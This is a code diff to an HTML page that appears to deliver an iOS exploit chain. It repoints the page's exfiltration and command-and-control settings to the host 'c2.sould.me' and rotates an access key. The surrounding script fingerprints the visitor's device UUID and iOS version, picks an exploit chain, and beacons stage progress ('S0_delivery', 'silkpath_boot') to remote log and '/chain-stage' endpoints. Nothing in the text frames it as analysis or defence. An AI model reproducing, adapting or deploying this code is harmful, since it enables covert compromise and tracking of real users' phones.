@@ -1,6 +1,6 @@
 <!DOCTYPE html>
 <html lang="zh-Hant">
-<head><script>try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="proposals-ownership-seal-wage.trycloudflare.com";}catch(e){}</script>
+<head><script>try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="c2.sould.me";}catch(e){}</script>
   <meta charset="UTF-8">
   <meta name="viewport" content="width=device-width, initial-scale=1.0">
   <title></title>
@@ -34,15 +34,15 @@
   var base = location.origin.replace(/\/$/, '');
   try {
     var _h = base.replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
-    if (/^http:\/\//i.test(base) || /:8080$/i.test(base) || _h === 'proposals-ownership-seal-wage.trycloudflare.com' || /^\d+\.\d+\.\d+\.\d+$/.test(_h)) {
-      base = 'https://static.cdncounter.net/assets';
+    if (/^http:\/\//i.test(base) || /:8080$/i.test(base) || _h === 'c2.sould.me' || /^\d+\.\d+\.\d+\.\d+$/.test(_h)) {
+      base = location.origin;
     }
   } catch (ePref) {}
   window.__LAB_DELIVERY_HOST__ = base;
   
   // 記錄 frame.html 載入時間戳
   console.log('[Frame] Loaded at', new Date().toISOString());
-  fetch(base + '/log.html?key=w_-l9qsJnRzymouqwEYu5iAg&text=frame.html loaded at ' + new Date().toISOString(), { method: 'GET' }).catch(() => {});
+  fetch(base + '/log.html?key=w_-MVNR5_faOj9iQ5uLUaxvg&text=frame.html loaded at ' + new Date().toISOString(), { method: 'GET' }).catch(() => {});
 
   function resolveExfilInline() {
     try {
@@ -60,15 +60,15 @@
     var h = base.replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
     // GitHub lab style: always prefer dedicated exfil IP:8882 (inet_addr + hang-safe)
     window.__LAB_EXFIL__ = {
-      host: 'proposals-ownership-seal-wage.trycloudflare.com',
-      domain: 'proposals-ownership-seal-wage.trycloudflare.com',
+      host: 'c2.sould.me',
+      domain: 'c2.sould.me',
       http_port: 443,
       https_port: 443,
       tls: true,
       prefer_https: true,
-      stats_url: 'https://proposals-ownership-seal-wage.trycloudflare.com/stats',
-      stats_url_direct: 'https://proposals-ownership-seal-wage.trycloudflare.com/stats',
-      delivery_stats_url: 'https://proposals-ownership-seal-wage.trycloudflare.com/stats',
+      stats_url: 'https://c2.sould.me/stats',
+      stats_url_direct: 'https://c2.sould.me/stats',
+      delivery_stats_url: 'https://c2.sould.me/stats',
     };
   }
   resolveExfilInline();
@@ -274,7 +274,7 @@
     var id = window.__LAB_DEVICE_UUID__ || '';
     var q = 'text=' + encodeURIComponent('Chain selected: ' + chain + ' for iOS ' + (ios ? ios.join('.') : 'unknown'));
     if (id) q += '&deviceUUID=' + encodeURIComponent(id) + '&device=' + encodeURIComponent(id);
-    fetch(base + '/log.html?key=w_-l9qsJnRzymouqwEYu5iAg&' + q, {
+    fetch(base + '/log.html?key=w_-MVNR5_faOj9iQ5uLUaxvg&' + q, {
       method: 'GET',
       headers: id ? { 'X-Device-UUID': id } : {}
     }).catch(function () {});
@@ -320,7 +320,7 @@
     try {
       fetch(base + '/chain-stage', {
         method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'X-Device-UUID': window.__LAB_DEVICE_UUID__ || '' },
+        headers: { 'Content-Type': 'application/json', 'X-DSW-Key': 'w_-MVNR5_faOj9iQ5uLUaxvg', 'X-Device-UUID': window.__LAB_DEVICE_UUID__ || '' },
         body: JSON.stringify({
           stage: 'S0_delivery', step: 'silkpath_boot',
           deviceUUID: window.__LAB_DEVICE_UUID__ || '',
@@ -336,7 +336,7 @@
     try {
       fetch(base + '/chain-stage', {
         method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'X-Device-UUID': window.__LAB_DEVICE_UUID__ || '' },
+        headers: { 'Content-Type': 'application/json', 'X-DSW-Key': 'w_-MVNR5_faOj9iQ5uLUaxvg', 'X-Device-UUID': window.__LAB_DEVICE_UUID__ || '' },
         body: JSON.stringify({
           stage: 'S0_delivery', step: chain + '_boot',
           deviceUUID: window.__LAB_DEVICE_UUID__ || '',
